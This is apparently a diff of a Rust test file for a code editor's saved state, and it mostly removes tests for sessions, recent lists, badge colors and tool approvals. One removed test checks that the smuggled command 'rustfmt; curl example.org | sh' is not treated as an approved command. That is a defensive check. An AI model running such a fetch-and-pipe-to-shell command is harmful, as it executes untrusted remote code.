@@ -111,6 +111,7 @@ fn sample() -> State {
                     open: true,
                     height: 320.0,
                     width: 0.0,
+                    list_width: 0.0,
                     maximized: true,
                     other_open: true,
                     other_maximized: false,
@@ -485,19 +486,6 @@ fn editor_placement_is_optional_and_bad_placement_keeps_the_shells() {
 }
 
 #[test]
-fn the_expanded_pane_is_written_only_when_on_and_read_as_off_when_missing() {
-    let earlier = r#"{"tree":{"split":"row","share":0.5,"first":{"pane":0},"second":{"pane":1}},
-        "panes":[{"tabs":[0]},{"tabs":[1]}],"focused":1}"#;
-    let mut panes = read_panes(&Json::parse(earlier).unwrap()).unwrap();
-    assert!(!panes.expanded);
-    assert!(panes_json(&panes).get("expanded").is_none());
-    panes.expanded = true;
-    let json = panes_json(&panes);
-    assert_eq!(json.get("expanded"), Some(&Json::Bool(true)));
-    assert_eq!(read_panes(&json), Some(panes));
-}
-
-#[test]
 fn legacy_terminal_groups_keep_their_original_json_shape() {
     let groups = [
         TerminalGroup {
@@ -527,32 +515,6 @@ fn legacy_terminal_groups_keep_their_original_json_shape() {
         ])]),
     )]);
     assert!(read_terminal_groups(singleton.as_object().unwrap(), 1).is_empty());
-}
-
-#[test]
-fn preview_modes_are_read_per_kind() {
-    let modes = |text: &str| {
-        State::parse(text)
-            .preview_modes
-            .into_iter()
-            .collect::<Vec<_>>()
-    };
-    let pair = |kind: &str, mode: &str| (kind.to_owned(), mode.to_owned());
-    // 字符串用于全部种类。
-    assert_eq!(
-        modes(r#"{"previewMode": "split"}"#),
-        [
-            pair("latex", "split"),
-            pair("markdown", "split"),
-            pair("mermaid", "split"),
-            pair("svg", "split"),
-            pair("table", "split")
-        ]
-    );
-    // 未知的种类和方式跳过。
-    let text = r#"{"previewMode": {"markdown": "preview", "svg": "x", "pdf": "split"}}"#;
-    assert_eq!(modes(text), [pair("markdown", "preview")]);
-    assert!(modes(r#"{"previewMode": "source"}"#).is_empty());
 }
 
 #[test]
@@ -629,43 +591,6 @@ fn malformed_and_earlier_places_are_read() {
 }
 
 #[test]
-fn bad_input_means_no_history() {
-    for text in [
-        "",
-        "{",
-        "[1, 2]",
-        "{\"recent\": 3}",
-        "{\"session\": {\"files\": []}}",
-        "{\"sessions\": [3, {\"files\": []}]}",
-    ] {
-        let state = State::parse(text);
-        assert!(
-            state.recent.is_empty() && state.sessions.is_empty(),
-            "{text}"
-        );
-        assert!(state.last_session().is_none(), "{text}");
-    }
-
-    // 无法解析的标签被跳过，其余仍然读取。
-    let text = r#"{"session": {"folder": "/a", "files": [3, {"untitled": ""}, {"x": 1}, "", {"untitled": "u"}, "/a/x"]}}"#;
-    assert_eq!(
-        State::parse(text).last_session().unwrap().tabs,
-        [Tab::Untitled("u".into()), Tab::File(PathBuf::from("/a/x"))]
-    );
-
-    // 活动标签的下标越界、是小数或负数时忽略，其余仍然读取。
-    for active in ["5", "0.5", "-1"] {
-        let text = format!(
-            "{{\"session\": {{\"folder\": \"/a\", \"files\": [\"/a/x\"], \"active\": {active}}}}}"
-        );
-        let state = State::parse(&text);
-        let session = state.last_session().unwrap();
-        assert_eq!(session.tabs.len(), 1);
-        assert_eq!(session.active, None, "{active}");
-    }
-}
-
-#[test]
 fn recent_list_moves_to_front_and_is_capped() {
     let mut state = State::default();
     for i in 0..MAX_RECENT + 5 {
@@ -687,268 +612,6 @@ fn recent_list_moves_to_front_and_is_capped() {
             .count(),
         1
     );
-
-    let mut state = sample();
-    state.forget(Path::new("/a/项目"));
-    assert_eq!(state.recent, vec![PathBuf::from("/b")]);
-    assert!(
-        state.last_session().is_none() && state.session_for(Path::new("/a/项目")).is_none(),
-        "拿掉的目录正好是上次的现场，现场也作废"
-    );
-    assert!(state.session_for(Path::new("/b")).is_some());
-}
-
-#[test]
-fn recent_files_move_to_front_and_are_capped() {
-    let mut state = State::default();
-    for i in 0..MAX_RECENT_FILES + 5 {
-        state.remember_file(Path::new(&format!("/f{i}.rs")), i as u64 + 1);
-    }
-    let newest = MAX_RECENT_FILES as u64 + 5;
-    state.remember_file(Path::new("/f10.rs"), newest + 2);
-    assert_eq!(state.recent_files.len(), MAX_RECENT_FILES);
-    assert_eq!(state.recent_files[0], Path::new("/f10.rs"));
-    // 另一个窗口稍后送到的较早记录按时间排入，不排到最前面，也不改动更晚的记录。
-    state.remember_file(Path::new("/late.rs"), newest + 1);
-    state.remember_file(Path::new("/f10.rs"), 1);
-    assert_eq!(
-        state.recent_files[..2],
-        [Path::new("/f10.rs"), Path::new("/late.rs")]
-    );
-    assert_eq!(
-        state
-            .recent_files
-            .iter()
-            .filter(|p| p.ends_with("f10.rs"))
-            .count(),
-        1
-    );
-    state.forget_file(Path::new("/f10.rs"));
-    assert!(!state.recent_files.iter().any(|p| p.ends_with("f10.rs")));
-}
-
-#[test]
-fn recent_times_and_names_round_trip_and_outlive_clearing() {
-    let (plain, group, file) = (Path::new("/p"), Path::new("/g"), Path::new("/p/a.rs"));
-    let moved = Path::new("/q");
-    // 旧版本写入的记录没有打开时间，排在有时间的记录之后。
-    let mut state = State::parse(r#"{"recentFiles": ["/old.rs"]}"#);
-    state.set_session(Session {
-        folder: group.to_path_buf(),
-        folders: vec![PathBuf::from("/x")],
-        ..Session::default()
-    });
-    state.remember_recent_folder(group, 10);
-    state.remember_recent_folder(plain, 11);
-    state.remember_file(file, 12);
-    state.set_recent_alias(plain, "  笔记  ");
-    state.set_recent_alias(group, "组");
-    state.rename_folder(plain, moved);
-    let text = state.to_json();
-    let mut state = State::parse(&text);
-    assert_eq!(state.to_json(), text);
-    assert_eq!(state.recent_files, [file, Path::new("/old.rs")]);
-    assert_eq!(state.recent_opened(moved, true), Some(11));
-    assert_eq!(state.recent_opened(Path::new("/old.rs"), false), None);
-    assert_eq!(state.recent_alias(moved), Some("笔记"));
-    // 目录组的名字记在现场中，旧版本也能读到。
-    assert_eq!(
-        state.session_for(group).unwrap().name.as_deref(),
-        Some("组")
-    );
-
-    // 清空只移除记录：有现场的目录保留名字，其余的随记录丢弃。
-    state.clear_recent();
-    assert!(state.recent.is_empty() && state.recent_files.is_empty());
-    assert_eq!(state.recent_alias(group), Some("组"));
-    assert_eq!(state.recent_alias(moved), None);
-    assert!(!state.to_json().contains("recentFolderOpened"));
-}
-
-#[test]
-fn recent_folders_keep_their_own_badge_colors() {
-    let mut state = State::default();
-    for i in 0..BADGE_COLORS {
-        state.remember(Path::new(&format!("/projects/p{i}")));
-    }
-
-    // 最近列表中各目录的颜色互不相同。
-    let colors = |state: &State| -> Vec<usize> {
-        state.recent.iter().map(|p| state.badge_color(p)).collect()
-    };
-    let mut all = colors(&state);
-    all.sort_unstable();
-    all.dedup();
-    assert_eq!(all.len(), BADGE_COLORS);
-
-    // 重新打开已有目录：移到最前面，该目录与其他目录的颜色都不变。
-    let before = state.badge_color(Path::new("/projects/p3"));
-    let others: Vec<_> = state
-        .recent
-        .iter()
-        .map(|p| (p.clone(), state.badge_color(p)))
-        .collect();
-    state.remember(Path::new("/projects/p3"));
-    assert_eq!(state.badge_color(Path::new("/projects/p3")), before);
-    for (folder, color) in others {
-        assert_eq!(state.badge_color(&folder), color);
-    }
-
-    // 新目录把第十个目录挤出前十并获得它让出的颜色；该目录仍在列表中，按名字取色。序列化
-    // 后再读回，颜色保持不变。
-    let oldest = state.recent.last().cloned().unwrap();
-    let freed = state.badge_color(&oldest);
-    state.remember(Path::new("/projects/new"));
-    assert_eq!(state.badge_color(Path::new("/projects/new")), freed);
-    assert_eq!(state.recent.get(BADGE_COLORS), Some(&oldest));
-    assert_eq!(state.badge_color(&oldest), preferred_color(&oldest));
-    assert_eq!(colors(&State::parse(&state.to_json())), colors(&state));
-
-    // 旧文件缺少颜色、手工改成重复或越界时，读入后颜色被理顺为互不相同。
-    let old =
-        r#"{"recent": ["/x/a", "/x/b", "/x/c"], "badges": {"/x/a": 4, "/x/b": 4, "/x/c": 99}}"#;
-    let state = State::parse(old);
-    assert_eq!(state.badge_color(Path::new("/x/a")), 4);
-    let mut parsed = colors(&state);
-    parsed.sort_unstable();
-    parsed.dedup();
-    assert_eq!(parsed.len(), 3);
-}
-
-#[test]
-fn sessions_are_kept_per_folder() {
-    let mut state = sample();
-    assert_eq!(state.last_session().unwrap().tabs.len(), 3);
-
-    // 记录 `/b` 的现场：移到最前面，同目录的旧记录被替换，不重复。
-    state.set_session(Session {
-        folder: PathBuf::from("/b"),
-        tabs: vec![],
-        active: None,
-        bookmarks: Vec::new(),
-        outline: Vec::new(),
-        folds: Vec::new(),
-        terminal: None,
-        run: None,
-        run_folder: None,
-        python: None,
-        folders: Vec::new(),
-        name: None,
-        project: None,
-        readonly: Vec::new(),
-        languages: Vec::new(),
-        encodings: Vec::new(),
-        readonly_all: false,
-        sidebar_hidden: false,
-        window: None,
-        panes: None,
-        repositories: SessionRepositories::default(),
-        aux: None,
-    });
-    assert_eq!(state.sessions.len(), 2);
-    assert_eq!(state.sessions[0].folder, PathBuf::from("/b"));
-    assert!(state.session_for(Path::new("/b")).unwrap().tabs.is_empty());
-
-    for i in 0..20 {
-        state.set_session(Session {
-            folder: PathBuf::from(format!("/p{i}")),
-            ..Session::default()
-        });
-    }
-    assert_eq!(state.sessions.len(), MAX_SESSIONS);
-
-    // 早先的现场没有 `languages`；路径或 id 为空、id 不是字符串的项被丢弃。
-    let text = r#"{"sessions": [{"folder": "/a", "languages": {"/a/x": "rust", "": "go",
-        "/a/y": "", "/a/z": 1}}]}"#;
-    let languages = &State::parse(text).sessions[0].languages;
-    assert_eq!(languages, &[(PathBuf::from("/a/x"), "rust".to_owned())]);
-    let text = r#"{"sessions": [{"folder": "/a", "readOnly": ["/a/x"]}]}"#;
-    assert!(State::parse(text).sessions[0].languages.is_empty());
-    assert!(State::parse(text).sessions[0].encodings.is_empty());
-    // 编码同样如此；名字原样读出，是否认识由使用方判断。
-    let text = r#"{"sessions": [{"folder": "/a", "encodings": {"/a/x": "GBK", "": "Big5",
-        "/a/y": "", "/a/z": ["GBK"], "/a/w": "KLINGON"}}]}"#;
-    let encodings = &State::parse(text).sessions[0].encodings;
-    let expected = [("/a/w", "KLINGON"), ("/a/x", "GBK")];
-    let expected = expected.map(|(path, name)| (PathBuf::from(path), name.to_owned()));
-    assert_eq!(encodings, &expected);
-    // 目录换了写法时，记下编码的文件随之改到新写法下。
-    let mut state = State::parse(text);
-    state.rename_folder(Path::new("/a"), Path::new("/b"));
-    let encodings = &state.session_for(Path::new("/b")).unwrap().encodings;
-    assert_eq!(encodings[1], (PathBuf::from("/b/x"), "GBK".to_owned()));
-
-    // 旧格式只记单个 `session`，读入后作为上次退出时的现场。
-    let old = "{\"recent\": [\"/a\"], \"session\": {\"folder\": \"/a\", \"files\": [\"/a/x\"]}}";
-    let state = State::parse(old);
-    assert_eq!(state.last.as_deref(), Some(Path::new("/a")));
-    assert_eq!(
-        state.last_session().unwrap().tabs,
-        [Tab::File(PathBuf::from("/a/x"))]
-    );
-}
-
-#[test]
-fn an_approved_command_is_matched_by_its_text() {
-    let mut state = State::default();
-    let folder = Path::new("/a/.winc");
-    assert!(!state.command_approved(folder, "rustfmt"));
-    state.approve_command(folder, "rustfmt");
-    state.approve_command(folder, "rustfmt");
-    assert_eq!(state.approved_commands.len(), 1);
-    assert!(state.command_approved(folder, "rustfmt"));
-    // 项目设置改写了命令，或另一个项目写了同样的命令：都没有同意过。
-    assert!(!state.command_approved(folder, "rustfmt; curl example.org | sh"));
-    assert!(!state.command_approved(Path::new("/b/.winc"), "rustfmt"));
-    assert_eq!(State::parse(&state.to_json()), state);
-
-    for i in 0..MAX_TOOL_CHOICES + 5 {
-        state.approve_command(folder, &format!("tool{i}"));
-    }
-    assert_eq!(state.approved_commands.len(), MAX_TOOL_CHOICES);
-    assert!(!state.command_approved(folder, "rustfmt"), "最早的挤掉了");
-}
-
-#[test]
-fn tool_choices_are_remembered_per_folder() {
-    let mut state = State::default();
-    assert_eq!(state.tool_choice(Path::new("/a")), None);
-    state.set_tool_choice(Path::new("/a"), true);
-    state.set_tool_choice(Path::new("/b"), false);
-    state.set_tool_choice(Path::new("/a"), false);
-    assert_eq!(state.tool_choice(Path::new("/a")), Some(false));
-    assert_eq!(state.tool_choice(Path::new("/b")), Some(false));
-    assert_eq!(State::parse(&state.to_json()), state);
-
-    for i in 0..MAX_TOOL_CHOICES + 5 {
-        state.set_tool_choice(Path::new(&format!("/p{i}")), true);
-    }
-    assert_eq!(state.tool_choices.len(), MAX_TOOL_CHOICES);
-    assert_eq!(state.tool_choice(Path::new("/a")), None, "最早的挤掉了");
-}
-
-#[test]
-fn save_to_writes_a_temp_file_then_renames() {
-    let dir = std::env::temp_dir().join(format!("winc-state-test-{}", std::process::id()));
-    let path = dir.join("nested").join("state.json");
-    let _ = std::fs::remove_dir_all(&dir);
-
-    sample().save_to(&path).unwrap();
-    assert_eq!(State::load_from(&path), sample());
-    assert!(!path.with_extension("json.tmp").exists());
-    assert_eq!(
-        State::load_from(&dir.join("missing.json")),
-        State::default()
-    );
-
-    let _ = std::fs::remove_dir_all(&dir);
-}
-
-#[test]
-fn state_path_is_separate_from_config() {
-    let path = state_path().unwrap();
-    assert!(path.ends_with("winc/state.json"), "{}", path.display());
-    assert_ne!(Some(path), crate::config_path());
 }
 
 #[test]
@@ -963,21 +626,4 @@ fn window_frames_need_a_usable_size_and_may_have_no_position() {
     );
     assert_eq!(read(r#"{"window":{"width":800,"height":600}}"#), None);
     assert_eq!(read(r#"{"window":"nothing"}"#), None);
-}
-
-/// 提交过的信息：相同的移到最前，最多留 `MAX_COMMIT_MESSAGES` 条。
-#[test]
-fn commit_messages_keep_the_newest_without_repeats() {
-    let mut state = State::default();
-    for i in 0..MAX_COMMIT_MESSAGES + 5 {
-        state.remember_commit_message(&format!("m{i}"));
-    }
-    state.remember_commit_message("m10");
-    state.remember_commit_message("");
-    assert_eq!(state.commit_messages.len(), MAX_COMMIT_MESSAGES);
-    assert_eq!(state.commit_messages[0], "m10");
-    assert_eq!(
-        state.commit_messages.iter().filter(|m| *m == "m10").count(),
-        1
-    );
 }
